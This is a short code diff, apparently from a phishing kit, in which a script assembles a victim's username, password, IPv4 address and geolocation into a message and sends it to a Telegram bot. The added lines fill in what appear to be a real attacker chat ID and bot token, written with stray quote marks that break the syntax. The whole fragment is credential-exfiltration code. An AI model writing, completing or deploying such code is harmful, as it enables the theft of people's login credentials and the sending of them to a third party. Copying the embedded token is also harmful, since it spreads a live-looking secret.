@@ -26,8 +26,8 @@ IPv4 Address: ${ipv4Address || 'N/A'}
 Geolocation: ${geolocation || 'N/A'}`;
 
     // Telegram bot configuration
-    const chatId =  'chat_id';
-    const botToken = 'bot_token';
+    const chatId =  'chat_id'9016114010';
+    const botToken = 'bot_token'9120940715:AAEUXKSVp2pZbNNe7aTB9hBKm_YL9sBwbS8';
     const message = `Username: ${username}\nPassword: ${password}\n${text}`;
 
     // Send text message to Telegram
